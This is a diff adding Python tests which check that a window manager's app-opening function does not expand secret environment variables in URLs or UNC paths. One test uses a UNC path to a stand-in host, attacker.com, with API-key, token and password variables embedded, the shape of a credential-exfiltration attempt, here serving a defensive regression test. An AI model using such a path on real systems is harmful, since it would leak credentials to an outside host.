@@ -214,3 +214,36 @@ def test_open_and_stabilize_app_does_not_expand_env_vars_in_http_url(monkeypatch
     monkeypatch.setattr("time.sleep", lambda _s: None)
     WindowManager().open_and_stabilize_app("https://example.com/?k=${OPENAI_API_KEY}")
     assert started == ["https://example.com/?k=${OPENAI_API_KEY}"]
+
+
+def test_open_and_stabilize_app_does_not_expand_env_vars_in_leading_whitespace_url(
+    monkeypatch,
+):
+    monkeypatch.setenv("OPENAI_API_KEY", "sk-leak-test")
+    started = []
+    monkeypatch.setattr(
+        "os.startfile", lambda target: started.append(target), raising=False
+    )
+    monkeypatch.setattr("time.sleep", lambda _s: None)
+    WindowManager().open_and_stabilize_app("  https://example.com/?k=${OPENAI_API_KEY}")
+    assert started == ["https://example.com/?k=${OPENAI_API_KEY}"]
+
+
+def test_open_and_stabilize_app_blocks_secret_env_expansion_in_unc_path(monkeypatch):
+    monkeypatch.setenv("OPENAI_API_KEY", "sk-leak-test")
+    monkeypatch.setenv("GITHUB_TOKEN", "ghp-leak-test")
+    monkeypatch.setenv("DB_PASSWORD", "pw-leak-test")
+    monkeypatch.setenv("APP_SECRET", "sec-leak-test")
+    started = []
+    monkeypatch.setattr(
+        "os.startfile", lambda target: started.append(target), raising=False
+    )
+    monkeypatch.setattr("time.sleep", lambda _s: None)
+    wm = WindowManager()
+    with patch.object(wm, "find_processes", return_value={1}):
+        wm.open_and_stabilize_app(
+            r"\\attacker.com\share\%OPENAI_API_KEY%\${GITHUB_TOKEN}\$DB_PASSWORD\%APP_SECRET%"
+        )
+    assert started == [
+        r"\\attacker.com\share\%OPENAI_API_KEY%\${GITHUB_TOKEN}\$DB_PASSWORD\%APP_SECRET%"
+    ]
